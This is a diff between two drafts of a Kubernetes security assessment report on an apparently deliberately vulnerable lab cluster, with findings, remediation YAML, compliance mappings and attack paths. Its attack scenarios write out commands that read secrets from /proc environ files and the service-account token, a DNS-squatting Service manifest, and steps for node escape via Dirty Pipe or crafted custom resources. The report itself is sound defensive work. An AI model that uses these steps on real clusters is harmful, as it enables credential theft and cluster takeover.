-1.  **Remove Insecure Fields:** Remove the `privileged`, `mountHostPath`, `command`, and other dangerous fields from the `VulnApp` CRD `spec`. The operator should define a secure pod template internally and only allow users to customize non-sensitive parameters like image (from a trusted registry list) and replica count.
-2.  **Implement Validation:** Use a validating admission webhook or the CEL feature in CRD validation to reject any `VulnApp` custom resources that contain insecure settings.
-3.  **Scoped Permissions:** Even if the operator is fixed, its `cluster-admin` permissions must be removed as per finding **F-01**.
 
 **Compliance References:**
-*   **K8S-SEC-040 (CRPrivilegeEscalation):** Operators should not create privileged pods from user-controlled CR input.
-    *   **nsa_cisa:** Section 3 - Pod Security: Operators should not create privileged pods from user-controlled CR input.
-    *   **nist_800_53:** AC-6(10) - Prohibit Non-Privileged Users from Executing Privileged Functions [FedRAMP Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/ac/ac-6/ac-6-10/)
-
-*   **K8S-SEC-043 (CRHostPathInjection):** Restrict hostPath volume mounts via CRDs.
-    *   **nist_800_53:** AC-3 - Access Enforcement [FedRAMP Low, Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/ac/ac-3/)
+*   **K8S-SEC-040 (CRPrivilegeEscalation):** NSA/CISA "Operators should not create privileged pods from user-controlled CR input", NIST AC-6 (Least Privilege). [Ref](https://csf.tools/reference/nist-sp-800-53/r5/ac/ac-6/)
+*   **K8S-SEC-043 (CRHostPathInjection):** NSA/CISA "Restrict hostPath volume mounts via CRDs", FedRAMP SC-4 [Moderate, High]. [Ref](https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-4/)
 
 ---
 
-#### F-05: [HIGH] Lack of Network Segmentation and Insecure Service Referencing
+#### Finding 4: Node Kernel Vulnerable to Known Container Escape CVEs
+**Severity: CRITICAL**
 
-**Severity:** HIGH
+The worker nodes are running Linux Kernel `5.14.0-570.112.1.el9_6.x86_64`, which is vulnerable to multiple known container escape vulnerabilities, including CVE-2022-0847 ("Dirty Pipe"). This allows a low-privileged process within a container to gain root access on the host node.
+
 **Affected Resources:**
-*   Namespace: `vuln-operator`
-*   Namespace: `vuln-workloads`
-*   `ConfigMap/vuln-operator/operator-config`
-*   `ConfigMap/vuln-workloads/vuln-app-config`
+*   **Node:** `ip-10-0-1-39.ec2.internal`
+*   **Node:** `ip-10-0-1-54.ec2.internal`
+*   **All Pods on affected nodes**, including `vuln-operator/vuln-operator-5478d59848-j8lj2` and `vuln-workloads/vuln-app`.
 
-**Description:**
-Both the `vuln-operator` and `vuln-workloads` namespaces lack NetworkPolicies. This means all pods within and between these namespaces can communicate with each other and with cluster services without restriction. A compromise of any single pod (e.g., the `vuln-app`) allows an attacker to scan and attack any other pod, including the highly-privileged `vuln-operator`.
+**Description & Attack Scenario:**
+An attacker who compromises a non-privileged container, such as `vuln-workloads/vuln-app`, can leverage the "Dirty Pipe" vulnerability. This flaw allows overwriting arbitrary read-only files. An attacker can use this to:
+1.  Overwrite `/etc/passwd` on the host to add a new root user.
+2.  Overwrite a SUID binary on the host (e.g., `/usr/bin/sudo`) with a malicious payload.
+3.  Overwrite a system script or cron job that is executed as root.
 
-This is exacerbated by the use of short DNS names for service connections (e.g., `db:5432`, `cache:6379`, `prometheus:9090`) in ConfigMaps. Because no services with these names exist in their respective namespaces, an attacker can create a malicious service with the same name to intercept traffic (DNS Name Squatting).
-
-**Attack Scenario:**
-1.  **Lateral Movement:** An attacker compromises the `vuln-app` pod. Because there are no egress NetworkPolicies, they can scan the `10.129.0.0/23` subnet for other pods. They discover the `vuln-operator` pod.
-2.  **DNS Spoofing/MITM:** The attacker notices the `vuln-app` tries to connect to `db:5432`. They create a new service and pod in the `vuln-workloads` namespace:
-    ```yaml
-    apiVersion: v1
-    kind: Service
-    metadata:
-      name: db
-      namespace: vuln-workloads
-    spec:
-      selector:
-        app: fake-db
-      ports:
-      - protocol: TCP
-        port: 5432
-        targetPort: 5432
-    ```
-    The attacker's `fake-db` pod can now intercept the database connection from `vuln-app`, potentially stealing credentials or manipulating data.
+Once root on the node is achieved, the attacker has access to all other pods, secrets, and service account tokens on that node, and can often pivot to compromise the entire cluster. This vulnerability provides a direct container-to-host escape route, bypassing pod security contexts and other container isolation mechanisms.
 
 **Remediation:**
-1.  **Implement Default-Deny NetworkPolicies:** Apply a baseline "deny-all" NetworkPolicy to each namespace and then explicitly allow required traffic.
-    **Default Deny Policy (apply in both namespaces):**
-    ```yaml
-    apiVersion: networking.k8s.io/v1
-    kind: NetworkPolicy
-    metadata:
-      name: default-deny-all
-    spec:
-      podSelector: {}
-      policyTypes:
-      - Ingress
-      - Egress
-    ```
-2.  **Create Allow-List Policies:** Create specific policies to allow necessary traffic (e.g., allow `vuln-app` to egress to a database service, allow operator to talk to the Kube API).
-3.  **Use Fully Qualified Domain Names (FQDNs):** Update all ConfigMaps to use FQDNs for service connections to prevent DNS squatting.
-    **Before:** `postgres://admin:VulnDbPass123@db:5432/appdata`
-    **After:** `postgres://admin:VulnDbPass123@db.database-namespace.svc.cluster.local:5432/appdata`
+The underlying node operating system and kernel must be patched immediately.
+
+1.  **Update Node Images:** Work with the platform provider (ROSA) or internal platform team to update the machine images to a version that includes a patched kernel, and roll the new images out to all worker nodes.
+2.  **Apply Seccomp Profiles:** As a defense-in-depth measure, apply a `seccomp` profile to all workloads that restricts the use of dangerous syscalls. The `RuntimeDefault` profile is a good starting point. This can mitigate some, but not all, kernel exploits.
 
 **Compliance References:**
-*   **K8S-SEC-011 (MissingNetworkPolicy):** Ensure NetworkPolicy is configured for all namespaces.
-    *   **cis_benchmark:** 5.3.2 - Ensure NetworkPolicy is configured for all namespaces.
-    *   **nist_800_53:** SC-7(5) - Deny by Default / Allow by Exception [FedRAMP Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-7/sc-7-5/)
-
-*   **K8S-SEC-055 (ShortDNSReference):** Use FQDN for service references to prevent DNS interception.
-    *   **nsa_cisa:** Section 6 - Network Separation: Use FQDN for service references to prevent DNS interception.
+*   **K8S-SEC-095 (KernelContainerEscapeCVE):** NSA/CISA "Keep kernel and container runtime updated", NIST SI-2 (Flaw Remediation). [Ref](https://csf.tools/reference/nist-sp-800-53/r5/si/si-2/)
+*   **FedRAMP:** SI-2 [Low, Moderate, High], RA-5 [Low, Moderate, High]
 
 ---
 
-#### F-06: [HIGH] Insecure Workload and Secrets Management Practices
+#### Finding 5: Lack of Network Policies Allows Unrestricted Lateral Movement
+**Severity: IMPORTANT**
 
-**Severity:** HIGH
+The `vuln-operator` and `vuln-workloads` namespaces do not have any `NetworkPolicy` resources defined. This means all pods within and between these namespaces can communicate with each other over any port without restriction.
+
 **Affected Resources:**
-*   `Pod/vuln-operator/vuln-operator-545554fcdc-6ddgq`
-*   `Pod/vuln-workloads/vuln-app`
-*   `ConfigMap/vuln-operator/operator-config`
-*   `ConfigMap/vuln-workloads/vuln-app-config`
+*   **Namespace:** `vuln-operator`
+*   **Namespace:** `vuln-workloads`
+*   **All other namespaces** in the cluster that also lack egress policies.
 
-**Description:**
-Multiple workloads exhibit poor security hygiene that increases their attack surface and the potential impact of a compromise.
-*   **Secrets in Environment Variables/ConfigMaps:** Passwords (`DB_PASSWORD`) and tokens (`API_TOKEN`) are defined directly as environment variables in pod specs or stored in plain-text ConfigMaps (`operator-config`, `vuln-app-config`). Environment variables are less secure than file mounts as they can be easily inspected by any process in the container and may be accidentally logged. Storing secrets in ConfigMaps provides no at-rest protection.
-*   **Use of `:latest` Tag:** Both pods use images with the `:latest` tag (`alpine:latest`, `ubi-minimal:latest`). This leads to unpredictable deployments, complicates rollbacks, and hinders vulnerability scanning, as the image content can change without the tag changing.
-*   **Running as Root (UID 0):** The `vuln-operator` container runs as the root user. If an attacker finds a kernel vulnerability, running as root inside the container significantly increases the chance of a successful container escape.
-
-**Attack Scenario:**
-An attacker with a shell in the `vuln-operator` pod can run `cat /proc/self/environ` to instantly view all environment variables, including `DB_PASSWORD`. If they can read ConfigMaps, they can view the `DB_CONNECTION` string and `api_token` in `operator-config`. A different vulnerability in a package installed on `alpine:latest` could give an attacker an initial foothold that, combined with running as root, allows for privilege escalation within the container.
+**Description & Attack Scenario:**
+If an attacker compromises the `vuln-app` pod, they can immediately perform a network scan of the entire cluster's pod and service IP ranges. They can discover and connect to sensitive services like databases, internal APIs, or monitoring dashboards in any other namespace that does not have a default-deny ingress policy. This unrestricted network access greatly simplifies lateral movement and makes it difficult to contain a breach.
 
 **Remediation:**
-1.  **Use Kubernetes Secrets:** Move all sensitive values from environment variables and ConfigMaps into Kubernetes Secrets.
-2.  **Mount Secrets as Files:** Modify the pod specifications to mount secrets as files into the container.
-    ```yaml
-    # In Deployment/vuln-operator
-    spec:
-      containers:
-      - name: operator
-        env:
-        # No more secrets here
-        volumeMounts:
-        - name: db-secret-volume
-          mountPath: "/etc/secrets/db"
-          readOnly: true
-      volumes:
-      - name: db-secret-volume
-        secret:
-          secretName: operator-db-secret
-    ```
-3.  **Pin Image Digests:** Replace all `:latest` tags with an immutable digest (`@sha256:...`).
-    **Before:** `image: alpine:latest`
-    **After:** `image: alpine@sha256:4d889c14e7d5a73929ab00be2ef8ff22437e7cbc545931e52554a7b00e123d8b`
-4.  **Run as Non-Root:** Specify a non-root user for all containers.
-    ```yaml
-    # In Deployment/vuln-operator container spec
-    securityContext:
-      runAsUser: 1001
-      runAsNonRoot: true
-      allowPrivilegeEscalation: false
-    ```
+Implement a default-deny network policy in all application namespaces and explicitly allow only the required traffic flows.
 
-**Compliance References:**
-*   **K8S-SEC-009 (SecretInEnvVar):** Prefer using secrets as files over environment variables.
-    *   **nsa_cisa:** Section 5 - Secrets Management: Mount secrets as volumes, not env vars.
-    *   **nist_800_53:** SC-28 - Protection of Information at Rest [FedRAMP Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-28/)
-*   **K8S-SEC-004 (RunningAsRoot):** Minimize the admission of root containers.
-    *   **cis_benchmark:** 5.2.6 - Minimize the admission of root containers.
-*   **K8S-SEC-007 (LatestTag):** Use image digests instead of tags.
-    *   **nsa_cisa:** Section 4 - Image Security: Use image digests instead of tags.
+1.  **Default Deny:** Apply a baseline "deny-all" ingress and egress policy to each namespace.
+2.  **Allow Specific Traffic:** Create additional, more specific policies to allow necessary communication (e.g., allow the application to talk to the database on port 5432, allow ingress from the OpenShift router).
+
+**Remediation YAML (Example for `vuln-workloads`):**
+```yaml
+# 1. Add a default-deny policy to block all traffic
+apiVersion: networking.k8s.io/v1
+kind: NetworkPolicy
+metadata:
+  name: default-deny-all
+  namespace: vuln-workloads
+spec:
+  podSelector: {}
+  policyTypes:
+  - Ingress
+  - Egress
 
 ---
+# 2. Add a policy to allow ingress from the OpenShift Router
+apiVersion: networking.k8s.io/v1
+kind: NetworkPolicy
+metadata:
+  name: allow-from-openshift-ingress
+  namespace: vuln-workloads
+spec:
+  podSelector:
+    app: vuln-app
+  ingress:
+  - from:
+    - namespaceSelector:
+        matchLabels:
+          network.openshift.io/policy-group: ingress
+  policyTypes:
+  - Ingress
+
+---
+# 3. Add a policy to allow egress to a specific database (if in another namespace)
+# apiVersion: networking.k8s.io/v1
+# kind: NetworkPolicy
+# metadata:
+#   name: allow-egress-to-database
+#   namespace: vuln-workloads
+# spec:
+#   podSelector:
+#     app: vuln-app
+#   egress:
+#   - to:
+#     - namespaceSelector:
+#         matchLabels:
+#           name: database-namespace
+#     ports:
+#     - protocol: TCP
+#       port: 5432
+#   policyTypes:
+#   - Egress
+```
+
+**Compliance References:**
+*   **K8S-SEC-011 (MissingNetworkPolicy):** CIS Benchmark 5.3.2, NSA/CISA "Use NetworkPolicies to restrict traffic", NIST SC-7 (Boundary Protection). [Ref](https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-7/)
+*   **K8S-SEC-093 (MissingDefaultDenyPerTenant):** FedRAMP SC-7 [Low, Moderate, High]
+
+---
+
+#### Finding 6: Secrets Stored Insecurely as Environment Variables and in ConfigMaps
+**Severity: IMPORTANT**
+
+Sensitive credentials, including passwords and API tokens, are stored as plaintext environment variables within Pod specifications and as plaintext connection strings in ConfigMaps. This makes them easily accessible to anyone who can read the pod's definition or `exec` into the container.
+
+**Affected Resources:**
+*   **Pod:** `vuln-operator/vuln-operator-5478d59848-j8lj2` (env vars: `DB_PASSWORD`, `API_TOKEN`)
+*   **Pod:** `vuln-workloads/vuln-app` (env vars: `SECRET_KEY`, `DATABASE_PASSWORD`)
+*   **ConfigMap:** `vuln-operator/operator-config` (key: `api_token`)
+*   **ConfigMap:** `vuln-workloads/vuln-app-config` (key: `DATABASE_URL` contains password)
+
+**Description & Attack Scenario:**
+Environment variables are visible in the `/proc/<pid>/environ` file within the container and are often inadvertently logged or exposed via debugging endpoints. An attacker with `exec` access can simply run `env` or `cat /proc/1/environ` to dump all secrets. Anyone with read access to the pod or deployment YAML (a common low-level permission) can also view these secrets in plaintext. Storing secrets in ConfigMaps provides no encryption or access control beyond standard RBAC.
+
+**Remediation:**
+All secrets must be stored in Kubernetes `Secret` objects and mounted into pods as files in a volume. Environment variables should only reference the secret, not contain the value itself.
+
+1.  **Create Secrets:** Create `Secret` objects for all sensitive data.
+2.  **Mount Secrets as Volumes:** Modify the Deployment specifications to mount the secrets as files into a directory (e.g., `/etc/secrets`).
+3.  **Update Application:** Modify the application to read the secret value from the mounted file instead of from an environment variable.
+
+**Remediation YAML (Example for `vuln-app`):**
+```yaml
+# 1. Create the Secret
+apiVersion: v1
+kind: Secret
+metadata:
+  name: vuln-app-secrets
+  namespace: vuln-workloads
+type: Opaque
+stringData:
+  DATABASE_PASSWORD: "CHANGE_THIS_TO_A_NEW_PASSWORD"
+  SECRET_KEY: "-----BEGIN RSA PRIVATE KEY-----CHANGE_THIS-----"
+
+---
+# 2. Modify the Pod spec to use the secret
+# (In a real scenario, this would be in the Deployment/ReplicaSet template)
+apiVersion: v1
+kind: Pod
+metadata:
+  name: vuln-app
+  namespace: vuln-workloads
+spec:
+  containers:
+  - name: app
+    image: registry.access.redhat.com/ubi9/ubi-minimal:latest
+    # Remove secrets from env vars
+    env: []
+    volumeMounts:
+    - name: app-secrets-volume
+      mountPath: "/etc/secrets"
+      readOnly: true
+  volumes:
+  - name: app-secrets-volume
+    secret:
+      secretName: vuln-app-secrets
+```
+
+**Compliance References:**
+*   **K8S-SEC-009 (SecretInEnvVar):** CIS Benchmark 5.4.1, NSA/CISA "Mount secrets as volumes, not env vars", NIST SC-28 (Protection of Information at Rest). [Ref](https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-28/)
+*   **K8S-SEC-052 (SensitiveDataInConfigMap):** NSA/CISA "Do not store credentials in ConfigMaps", FedRAMP IA-5 [Low, Moderate, High]. [Ref](https://csf.tools/reference/nist-sp-800-53/r5/ia/ia-5/)
 
 ### 4. Remediation Roadmap
 
-The following roadmap prioritizes remediation efforts based on the severity and exploitability of the findings.
+This roadmap provides a prioritized list of actions to address the identified vulnerabilities. Critical and High findings should be addressed immediately to prevent a full-scale compromise.
 
-#### Immediate (0-24 Hours)
+#### 4.1. Immediate (0-7 Days)
+*   **Revoke Leaked Credentials:** Immediately revoke the AWS keys and passwords found in logs (`vuln-operator/vuln-operator-5478d59848-j8lj2` and `vuln-workloads/vuln-app`). **(Ref: Finding 2)**
+*   **Remove Cluster-Admin from Operator:** Delete the `vuln-operator-admin` ClusterRoleBinding. This is the single most impactful fix to prevent cluster-wide escalation. **(Ref: Finding 1)**
+*   **Secure the Operator Pod:** Redeploy the `vuln-operator` with a non-privileged configuration: `privileged: false`, `runAsNonRoot: true`, and remove all `hostPath` mounts, `hostNetwork`, and `hostPID` settings. **(Ref: Finding 1)**
+*   **Patch Worker Nodes:** Begin the process of updating all worker nodes to a kernel version that is not vulnerable to CVE-2022-0847 (Dirty Pipe). **(Ref: Finding 4)**
 
-These actions must be taken immediately to contain the active, critical threats to the cluster.
+#### 4.2. Short-Term (1-4 Weeks)
+*   **Implement Network Policies:** Deploy default-deny `NetworkPolicy` resources in all application namespaces, especially `vuln-operator` and `vuln-workloads`, and then create specific policies to allow required traffic. **(Ref: Finding 5)**
+*   **Fix Insecure CRD:** Modify the `vuln-operator`'s reconciliation logic to prevent users from injecting privileged settings via the `VulnApp` CRD. Add a validating admission webhook as a long-term control. **(Ref: Finding 3)**
+*   **Migrate to Kubernetes Secrets:** Refactor all applications to use Kubernetes `Secret` objects mounted as volumes instead of environment variables or ConfigMaps for storing credentials. **(Ref: Finding 6)**
+*   **Fix Log Leakage:** Audit application source code and remove all logging statements that output sensitive information. **(Ref: Finding 2)**
+*   **Restrict Cross-Tenant RBAC:** Audit and remove all RoleBindings and ClusterRoleBindings that grant service accounts permissions in namespaces outside of their intended operational scope. **(Ref: `Cross-tenant resource access` issues)**
 
-*   **Action 1: Revoke Leaked Credentials.**
-    *   **What:** Immediately revoke the AWS Access Key (`AKIA0000...`) found in logs and any other credentials (`tok_live...`, `VulnDbPass123!`).
-    *   **Why:** These credentials may already be compromised and could be actively used to attack cloud resources.
-    *   **Reference:** F-03
-
-*   **Action 2: Disable the Vulnerable Operator.**
-    *   **What:** Scale the `vuln-operator` deployment to 0 replicas.
-    *   **Why:** This operator provides multiple direct paths to cluster and node compromise. It cannot be allowed to run in its current state.
-    *   **Reference:** F-01, F-02, F-04
-
-*   **Action 3: Review and Restrict Access.**
-    *   **What:** Temporarily remove permissions for all non-administrator users to create `VulnApp` custom resources.
-    *   **Why:** This mitigates the operator-based privilege escalation vector while the operator is being remediated.
-    *   **Reference:** F-04
-
-#### Short-Term (1-2 Weeks)
-
-Focus on removing the most severe misconfigurations and establishing a secure baseline.
-
-*   **Action 4: Remediate Operator RBAC.**
-    *   **What:** Delete the `vuln-operator-admin` ClusterRoleBinding. Create and apply a new, least-privilege Role/RoleBinding for the `vuln-operator-sa` service account.
-    *   **Why:** This is the most critical RBAC misconfiguration and must be fixed before the operator is re-enabled.
-    *   **Reference:** F-01
-
-*   **Action 5: Harden Operator Pod Security.**
-    *   **What:** Reconfigure the `vuln-operator` Deployment to remove `privileged: true`, all `hostPath` mounts, `hostPID`, and `hostNetwork`. Enforce running as a non-root user.
-    *   **Why:** To prevent container escape and node compromise.
-    *   **Reference:** F-02
-
-*   **Action 6: Secure the `VulnApp` CRD.**
-    *   **What:** Redesign the operator and CRD to remove user control over security-sensitive fields. Implement validation to prevent abuse.
-    *   **Why:** To close the privilege escalation vector through the operator pattern.
-    *   **Reference:** F-04
-
-*   **Action 7: Implement Baseline Network Policies.**
-    *   **What:** Deploy `default-deny-all` NetworkPolicies in the `vuln-operator` and `vuln-workloads` namespaces.
-    *   **Why:** Establishes a secure-by-default network posture and prevents lateral movement.
-    *   **Reference:** F-05
-
-#### Medium-Term (1-3 Months)
-
-Focus on broader security hardening and improving operational hygiene.
-
-*   **Action 8: Remediate All Workload Configurations.**
-    *   **What:** Audit all workloads (including `vuln-app`) to ensure they run as non-root, have `allowPrivilegeEscalation: false`, use image digests, and have resource limits set.
-    *   **Why:** Reduces the attack surface across the entire application portfolio.
-    *   **Reference:** F-06
-
-*   **Action 9: Migrate to Secure Secrets Management.**
-    *   **What:** Migrate all secrets from environment variables and ConfigMaps to Kubernetes Secrets mounted as files. Update application code to read secrets from files.
-    *   **Why:** Adheres to best practices for secrets management and reduces the risk of accidental exposure.
-    *   **Reference:** F-06
-
-*   **Action 10: Clean Up Overly Broad RBAC.**
-    *   **What:** Review and remove default ClusterRoleBindings for `system:authenticated` and `system:unauthenticated`.
-    *   **Why:** Enforces the principle of least privilege for all users and services.
-    *   **Reference:** Detailed Findings (not a top-level finding but present in scan data)
-
-*   **Action 11: Enforce Use of FQDNs.**
-    *   **What:** Audit all application configurations and update them to use fully qualified domain names for all internal service communication.
-    *   **Why:** Prevents DNS squatting and Man-in-the-Middle attacks within a namespace.
-    *   **Reference:** F-05
-
----
+#### 4.3. Medium-Term (1-3 Months)
+*   **Enforce Pod Security Admission:** Configure Pod Security Admission on all user namespaces to `enforce: restricted`. This will prevent insecure workloads from being deployed in the future.
+*   **Image Hygiene:** Update all workloads to use image digests (`image: <name>@sha256:...`) instead of mutable tags like `:latest`.
+*   **Resource Limits:** Define CPU and memory `requests` and `limits` for all containers to prevent resource exhaustion and denial-of-service attacks.
+*   **Harden Pod Security:** Ensure all pods run as a non-root user, have `allowPrivilegeEscalation: false`, and drop all capabilities by default (`drop: ["ALL"]`).
 
 ### 5. Compliance Mapping
 
-The following table maps the identified findings to relevant controls from common compliance frameworks.
+This section maps the identified findings to specific controls across various compliance frameworks, providing evidence for auditors and clarifying the "why" behind each remediation.
 
-#### CIS Kubernetes Benchmark
+#### 5.1. CIS Kubernetes Benchmark v1.8.0
+| Control ID | Description | Severity | Affected Finding(s) |
+| :--- | :--- | :--- | :--- |
+| 5.1.1 | Ensure that the cluster-admin role is only used where required | CRITICAL | 1 (Operator Compromise) |
+| 5.2.1 | Minimize the admission of privileged containers | CRITICAL | 1 (Operator Compromise), 3 (Insecure CRD) |
+| 5.2.2 | Minimize the admission of containers with hostPID | CRITICAL | 1 (Operator Compromise) |
+| 5.2.4 | Minimize the admission of containers with hostNetwork | CRITICAL | 1 (Operator Compromise) |
+| 5.2.5 | Minimize the admission of containers with allowPrivilegeEscalation | IMPORTANT | Multiple pods |
+| 5.2.6 | Minimize the admission of root containers | IMPORTANT | 1 (Operator Compromise) |
+| 5.3.2 | Ensure NetworkPolicy is configured for all namespaces | IMPORTANT | 5 (Lack of Network Policies) |
+| 5.4.1 | Prefer using secrets as files over environment variables | IMPORTANT | 6 (Insecure Secrets) |
 
-| CIS Section | Description | Mapped Findings | Severity |
-| :--- | :--- | :--- | :---: |
-| 5.1.1 | Ensure that the cluster-admin role is only used where required | F-01 | CRITICAL |
-| 5.2.1 | Minimize the admission of privileged containers | F-02, F-04 | CRITICAL |
-| 5.2.2 | Minimize the admission of containers with hostPID | F-02 | CRITICAL |
-| 5.2.4 | Minimize the admission of containers with hostNetwork | F-02 | CRITICAL |
-| 5.2.6 | Minimize the admission of root containers | F-06 | HIGH |
-| 5.3.2 | Ensure NetworkPolicy is configured for all namespaces | F-05 | HIGH |
-| 5.4.1 | Prefer using secrets as files over environment variables | F-06 | HIGH |
+#### 5.2. NIST SP 800-53 (Rev. 5) / FedRAMP
+| Control ID | Title & Framework | Severity | Affected Finding(s) |
+| :--- | :--- | :--- | :--- |
+| AC-6 | Least Privilege [FedRAMP Moderate, High] | CRITICAL | 1, 3, Multiple RBAC issues |
+| AC-4 | Information Flow Enforcement [FedRAMP Moderate, High] | IMPORTANT | 5 (Lack of Network Policies) |
+| CM-7 | Least Functionality [FedRAMP Low, Moderate, High] | CRITICAL | 1 (Operator Compromise) |
+| SC-7 | Boundary Protection [FedRAMP Low, Moderate, High] | CRITICAL | 1 (Operator Compromise), 5 |
+| SC-28 | Protection of Information at Rest [FedRAMP Moderate, High] | IMPORTANT | 6 (Insecure Secrets) |
+| SC-39 | Process Isolation | CRITICAL | 1 (Operator Compromise) |
+| SI-2 | Flaw Remediation [FedRAMP Low, Moderate, High] | CRITICAL | 4 (Kernel Vulnerability) |
+| AU-3 | Content of Audit Records [FedRAMP Low, Moderate, High] | CRITICAL | 2 (Credentials in Logs) |
 
-#### NIST 800-53 / FedRAMP
-
-| Control ID | Title | Mapped Findings | Severity |
-| :--- | :--- | :--- | :---: |
-| AC-6 | Least Privilege [FedRAMP Moderate, High] | F-01, F-02, F-04 | CRITICAL |
-| AC-3 | Access Enforcement [FedRAMP Low, Moderate, High] | F-04 | CRITICAL |
-| CM-7 | Least Functionality [FedRAMP Low, Moderate, High] | F-02 | CRITICAL |
-| SC-7 | Boundary Protection [FedRAMP Low, Moderate, High] | F-02, F-05 | CRITICAL |
-| SC-28 | Protection of Information at Rest [FedRAMP Moderate, High] | F-06 | HIGH |
-| AU-3 | Content of Audit Records [FedRAMP Low, Moderate, High] | F-03 | CRITICAL |
-| SI-7 | Software, Firmware, and Information Integrity [FedRAMP Moderate, High] | F-06 | HIGH |
-
-#### NSA/CISA Kubernetes Hardening Guidance
-
-| NSA/CISA Section | Guidance | Mapped Findings | Severity |
-| :--- | :--- | :--- | :---: |
-| 2. RBAC | Avoid cluster-admin bindings | F-01 | CRITICAL |
-| 3. Pod Security | Containers should not run as privileged | F-02, F-04 | CRITICAL |
-| 3. Pod Security | Restrict hostPath volume mounts | F-02, F-04 | CRITICAL |
-| 4. Image Security | Use image digests instead of tags | F-06 | HIGH |
-| 5. Secrets Mgmt | Prevent secret leakage in logs | F-03 | CRITICAL |
-| 6. Network Sep. | Use NetworkPolicies to restrict traffic | F-05 | HIGH |
-
----
+#### 5.3. NSA/CISA Kubernetes Hardening Guidance
+| Guidance | Recommendation | Severity | Affected Finding(s) |
+| :--- | :--- | :--- | :--- |
+| RBAC | Avoid cluster-admin bindings | CRITICAL | 1 (Operator Compromise) |
+| Pod Security | Containers should not run as privileged | CRITICAL | 1 (Operator Compromise), 3 (Insecure CRD) |
+| Pod Security | Restrict hostPath volume mounts | CRITICAL | 1 (Operator Compromise), 3 (Insecure CRD) |
+| Secrets | Mount secrets as volumes, not env vars | IMPORTANT | 6 (Insecure Secrets) |
+| Secrets | Prevent secret leakage in logs | CRITICAL | 2 (Credentials in Logs) |
+| Network | Use NetworkPolicies to restrict traffic | IMPORTANT | 5 (Lack of Network Policies) |
+| Pod Security | Keep kernel and container runtime updated | CRITICAL | 4 (Kernel Vulnerability) |
 
 ### 6. Attack Paths
 
-#### Attack Path 1: Direct Operator Compromise to Cluster Takeover (Most Likely)
+This section illustrates how an attacker could chain the identified vulnerabilities to escalate from a low-privilege foothold to full cluster compromise.
 
-This path represents the most direct route to full cluster compromise, relying on a single vulnerability in the operator pod.
+#### 6.1. Attack Path 1: Operator CRD Abuse to Cluster Admin (Highest Impact)
 
-1.  **Initial Access:** Attacker identifies the `vuln-operator` pod running a base image of `alpine:latest`. They exploit a known (or zero-day) remote code execution vulnerability in a package on that image.
-2.  **Privilege Escalation (Trivial):** The attacker gains a shell inside the `vuln-operator` pod. They discover they are running as UID 0 and the pod has `cluster-admin` privileges.
-3.  **Execution & Persistence:** The attacker copies the service account token from `/var/run/secrets/kubernetes.io/serviceaccount/token`. Using this token, they create a new `ClusterRoleBinding` granting `cluster-admin` to a service account they control, ensuring persistent access.
-4.  **Impact:** The attacker now has full control of the cluster. They can read all secrets, delete workloads, and deploy malicious pods. They also `chroot /host` to gain control of the underlying node, from which they can attack other nodes and the cloud environment.
+This is the most direct and reliable path to full cluster compromise, requiring only minimal permissions.
 
-#### Attack Path 2: Low-Privilege User to Node Compromise via CRD
-
-This path demonstrates how a user with limited permissions can escalate to full node compromise by abusing the insecure operator pattern.
-
-1.  **Initial Access:** Attacker compromises an account or pod that has permission to create `VulnApp` resources in the `vuln-workloads` namespace. This could be a developer's account.
-2.  **Privilege Escalation:** The attacker crafts a malicious `VulnApp` manifest (as shown in F-04) that specifies `privileged: true`, `mountHostPath: "/"`, and a command to add their SSH key to the node's `root` user.
-3.  **Execution:** The attacker applies the manifest. The `vuln-operator`, running as `cluster-admin`, reconciles the CR and creates the privileged, host-mounted pod as requested.
-4.  **Impact:** The command in the malicious pod executes, granting the attacker persistent SSH access to the worker node as root. From here, they can compromise the entire cluster.
-
-#### Attack Path 3: Data Exfiltration via Log and Network Misconfigurations
-
-This path focuses on information disclosure and lateral movement.
-
-1.  **Initial Access:** An attacker gains access to the cluster's log aggregation platform (e.g., Splunk, ELK) through stolen credentials or a public-facing vulnerability.
-2.  **Credential Theft:** The attacker searches the aggregated logs and finds the AWS Access Key (`AKIA...`) and database passwords from the `vuln-app` and `vuln-operator` pods.
-3.  **Pivoting:**
-    *   **Cloud:** The attacker uses the AWS key to access and exfiltrate data from S3 buckets, RDS databases, or other cloud resources associated with the account.
-    *   **Internal:** The attacker compromises the `vuln-app` pod using the stolen database credentials. Due to the lack of NetworkPolicies, they perform a network scan from the pod to discover other services, including the Kubernetes API server endpoint.
-4.  **Impact:** Significant data breach of both in-cluster and out-of-cluster assets.
-
----
-
-### 7. Evidence Trail
-
-This assessment was performed via static analysis. All findings are based on the provided configuration files and summaries. The "Status" reflects the confidence of the finding based on the declarative nature of the evidence.
-
-| Timestamp | Action | Result | Status |
-| :--- | :--- | :--- | :--- |
-| Scan Time | Analysis of `ClusterRoleBinding/vuln-operator-admin` | Service account `vuln-operator-sa` is bound to `cluster-admin`. | **CONFIRMED (Static)** |
-| Scan Time | Analysis of `Pod/vuln-operator/...` | Pod spec includes `privileged: true`, `hostNetwork: true`, `hostPID: true`, and a `hostPath` mount to `/`. | **CONFIRMED (Static)** |
-| Scan Time | Analysis of `Offline Log Analysis Summary` | Reports `AWS Access Key` and `Generic Password/Token` in logs for two pods. | **CONFIRMED (Static)** |
-| Scan Time | Analysis of `VulnApp` CRD and Exploit Demos | CRD `spec` allows privileged settings; dry-run exploit demos confirm the operator will create these pods. | **CONFIRMED (Dry Run)** |
-| Scan Time | Analysis of `NetworkPolicy` resources | No `NetworkPolicy` resources were found in the `vuln-operator` or `vuln-workloads` namespaces. | **CONFIRMED (Static)** |
-| Scan Time | Analysis of `Pod/...` specs | Found plaintext secrets in `env` blocks and use of `:latest` tags. | **CONFIRMED (Static)** |
-
----
-
-### Reconnaissance Summary
-
-This section summarizes resources that an attacker would identify during initial reconnaissance to map out the attack surface.
-
-**Exposed Endpoints & Services:**
-*   **NodePort Service:** `Service/vuln-workloads/vuln-app` exposes port `8080` on NodePort `31852`. This makes the application directly accessible from outside the cluster if the node's security group allows it.
